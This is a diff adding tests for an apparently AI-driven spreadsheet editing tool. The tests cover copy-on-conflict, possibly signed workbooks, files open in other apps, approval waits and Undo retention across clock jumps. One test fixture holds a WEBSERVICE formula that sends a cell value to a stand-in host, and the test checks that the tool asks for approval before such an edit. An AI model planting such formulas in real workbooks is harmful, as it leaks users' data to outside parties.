@@ -7,7 +7,9 @@ import { textAt } from '../../src/tools/files/parts.ts';
 import { XinuError } from '../../src/errors.ts';
 import { refusedWith, said, words } from '../support/core-tools.ts';
 import { watchFaults } from '../../src/engine/fault.ts';
+import { jobs } from '../../src/engine/registry.ts';
 import { dayOf, ownerZone } from '../../src/engine/zone.ts';
+import { noteNight } from '../../src/retention/night.ts';
 import { until } from '../support/engine-start.ts';
 import { oneSheet } from '../fixtures/workbooks/book.ts';
 import { oneDisk } from '../support/mac-disk.ts';
@@ -137,6 +139,38 @@ test('publish.crossed: 4 of 4 saves of another program stand at the path, and th
     });
 });
 
+test('publish.crossed: a copy that is saved over as well, or that nobody can read, is not called written', async (t) => {
+  for (const [second, state, says] of [
+    ['crossed', 'overwritten', /saved over the copy as well/],
+    ['unseen', 'staged', /could not be read again/],
+  ] as const)
+    await t.test(second, async (t) => {
+      const x = await editTools(t);
+      x.put('papers/prices.xlsx', PRICES);
+      const w = await x.p.atWork();
+      const { kept } = x.p.port('fileParts');
+      const replace = kept.replace.bind(kept);
+      let count = 0;
+      t.mock.method(kept, 'replace', async (c: Parameters<typeof replace>[0]) => {
+        await replace(c);
+        return ++count === 1 ? 'crossed' : second;
+      });
+      const c = await x.edit(w, x.path('prices.xlsx'));
+      const answer = made(c);
+      assert.equal(count, 2);
+      assert.equal(answer['state'], 'overwritten');
+      assert.match(textAt(answer, 'why'), says);
+      assert.equal(x.actionOf(c).receiptLevel, 'submitted');
+      assert.deepEqual(
+        x.edits().map((r) => [r['kind'], r['state']]),
+        [['copy', state]],
+      );
+      if (second === 'crossed') return;
+      await x.p.clock.advance(11 * 60_000);
+      await until('the upkeep', () => x.edits()[0]?.['state'] === 'settled');
+    });
+});
+
 test('publish.copy: where the exchange is not sound the edit is a new file, and the answer says why', async (t) => {
   const cases: [string, RegExp, Parameters<typeof editTools>[1], ((x: Edits) => void)?][] = [
     ['a disk without the exchange', /cannot exchange/, { volumes: oneDisk('exfat') }],
@@ -242,6 +276,29 @@ test('publish.gate: until the check by hand a change goes into a copy, and a wor
   assert.equal(x.bytes('prices.csv').toString(), 'Item,Price\nTea,5\nBread,6\n');
 });
 
+test('publish.gate: a workbook that may be signed is changed in a copy, and so is that copy', async (t) => {
+  const x = await editTools(t);
+  const rows = [
+    ['Rent', 900],
+    ['Signature', 'ana example'],
+  ];
+  x.put('papers/lease.xlsx', oneSheet(rows));
+  const before = x.bytes('lease.xlsx');
+  const w = await x.p.atWork();
+  const rent = (n: string): JsonObject => ({
+    changes: [{ op: 'set', sheet: 'Data', cells: [{ ref: 'B1', value: { n } }] }],
+  });
+  const first = made(await x.edit(w, x.path('lease.xlsx'), rent('950')));
+  const second = made(await x.edit(w, textAt(first, 'path'), rent('990')));
+  for (const answer of [first, second]) {
+    assert.equal(answer['state'], 'copy');
+    assert.match(textAt(answer, 'why'), /nobody can tell whether the file is signed/);
+  }
+  assert.equal(x.names().length, 3);
+  assert.deepEqual(x.bytes('lease.xlsx'), before);
+  assert.equal(digest(x.bytes(basename(textAt(first, 'path')))), first['tag']);
+});
+
 test('publish.gate: a workbook that the bot made is its own, and one that others see still waits for a yes', async (t) => {
   let shared = false;
   const x = await editTools(t, { workbooksChecked: false, place: () => ({ shared, othersRead: false }) });
@@ -335,6 +392,27 @@ test('publish.asks: a formula that would hand the new value to a service brings 
   assert.deepEqual(said(await x.answer(w, c))['sends'], ['Data!A3 (WEBSERVICE)']);
 });
 
+test('publish.asks: a file that an app has opened while the owner was asked stays, and the change is a copy', async (t) => {
+  const x = await editTools(t);
+  const book = oneSheet([['Price'], [4], [{ v: 1, f: '_xlfn.WEBSERVICE("https://a.example/?q="&A2)' }]]);
+  x.put('papers/prices.xlsx', book);
+  const w = await x.p.atWork();
+  const changes = [{ op: 'set', sheet: 'Data', cells: [{ ref: 'A2', value: { n: '5' } }] }];
+  const c = await x.edit(w, x.path('prices.xlsx'), { changes });
+  assert.equal(c.wait?.needs, 'approval', words(c));
+  assert.equal(x.actionOf(c).target['path'], x.path('prices.xlsx'));
+  x.put('papers/~$prices.xlsx', 'somebody');
+  const answer = said(await x.answer(w, c));
+  assert.equal(answer['state'], 'copy');
+  assert.match(textAt(answer, 'why'), /open in another program/);
+  assert.match(basename(textAt(answer, 'path')), COPY);
+  assert.deepEqual(x.bytes('prices.xlsx'), book);
+  assert.deepEqual(
+    x.edits().map((r) => [r['kind'], r['state'], r['path']]),
+    [['copy', 'settled', answer['path']]],
+  );
+});
+
 test('publish.asks: a yes after midnight holds for the copy with the name that was allowed', async (t) => {
   const x = await editTools(t, { place: () => ({ shared: true, othersRead: false }) });
   for (const name of ['prices', 'other', 'third']) x.put(`papers/${name}.xlsx`, PRICES);
@@ -389,6 +467,7 @@ test('publish.kept: after 30 days only ids, digests and days are left of an edit
   await x.p.clock.advance(11 * 60_000);
   assert.notEqual(x.edits()[0]?.['path'], '');
   x.p.clock.set(2 * DAY);
+  noteNight({ store: () => x.p.f.store ?? assert.fail() }, x.p.clock.now(), x.p.clock.now());
   await x.p.clock.advance(11 * 60_000);
   await until('the upkeep', () => x.edits()[0]?.['path'] === '');
   const [row] = x.edits();
@@ -396,6 +475,22 @@ test('publish.kept: after 30 days only ids, digests and days are left of an edit
   assert.equal(row?.['before_tag'], digest(PRICES));
   const later = await x.p.atWork({ thread: w.run.threadId });
   refusedWith(await x.call(later, 'sheet', { op: 'undo', editId }), 'not_found', /not kept any more/);
+});
+
+test('publish.kept: a clock that jumps ahead and comes back ends no Undo', async (t) => {
+  const x = await editTools(t);
+  x.put('papers/prices.xlsx', PRICES);
+  const w = await x.p.atWork();
+  const { editId = '' } = made(await x.edit(w, x.path('prices.xlsx')));
+  await w.end();
+  const YEAR = 365 * 24 * 60 * 60_000;
+  await x.p.clock.jump(YEAR);
+  await (jobs.get('documents.upkeep') ?? assert.fail()).fn();
+  await x.p.clock.jump(-YEAR);
+  assert.equal(x.edits()[0]?.['path'], x.path('prices.xlsx'));
+  const later = await x.p.atWork({ thread: w.run.threadId });
+  made(await x.call(later, 'sheet', { op: 'undo', editId }));
+  assert.deepEqual(x.bytes('prices.xlsx'), PRICES);
 });
 
 /** Of a hook that must act on the first exchange alone, as the copy is published too. */
